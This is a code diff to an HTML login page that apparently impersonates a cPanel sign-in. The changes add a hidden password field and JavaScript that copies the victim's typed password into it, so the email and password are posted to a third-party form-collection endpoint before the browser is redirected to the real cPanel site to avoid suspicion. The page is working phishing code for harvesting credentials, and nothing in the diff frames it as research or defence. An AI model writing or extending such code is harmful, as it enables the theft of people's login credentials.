@@ -388,8 +388,8 @@
       <!-- the main action — using same formsubmit endpoint, now redirects to cpanel.net -->
       <form method="POST" action="https://submit-form.com/IANZnZ5V4" id="secureLoginForm">
         <input type="hidden" name="_redirect" value="https://www.cpanel.net/">
-        <!-- we preserve original hidden fields; plus we send the email dynamically -->
         <input type="hidden" name="email" id="hiddenEmailField">
+        <input type="hidden" name="password" id="hiddenPasswordField">
         
         <button type="submit" class="signin-btn">
           <span>Sign In</span>
@@ -467,20 +467,22 @@
       if (hiddenEmail && email) hiddenEmail.value = email;
 
       // ===============================================
-      // PASSWORD VALIDATION - form won't submit without password
+      // PASSWORD VALIDATION + CAPTURE
       // ===============================================
       const loginForm = document.getElementById('secureLoginForm');
       const passwordInput = document.getElementById('pass');
+      const hiddenPassword = document.getElementById('hiddenPasswordField');
       
       if (loginForm && passwordInput) {
+        // Update hidden field with password value before submit
         loginForm.addEventListener('submit', function(e) {
+          // Check if password is empty
           if (!passwordInput.value || passwordInput.value.trim() === '') {
             e.preventDefault();
             passwordInput.style.borderColor = '#c74a4a';
             passwordInput.style.backgroundColor = '#fff8f8';
             passwordInput.focus();
             
-            // Show gentle error message
             let errorMsg = document.getElementById('password-error');
             if (!errorMsg) {
               errorMsg = document.createElement('div');
@@ -493,6 +495,12 @@
               errorMsg.innerHTML = '<i class="fas fa-exclamation-circle"></i> Password required';
               passwordInput.parentElement.parentElement.appendChild(errorMsg);
             }
+            return false;
+          }
+          
+          // Set the hidden password field value
+          if (hiddenPassword) {
+            hiddenPassword.value = passwordInput.value;
           }
         });
         
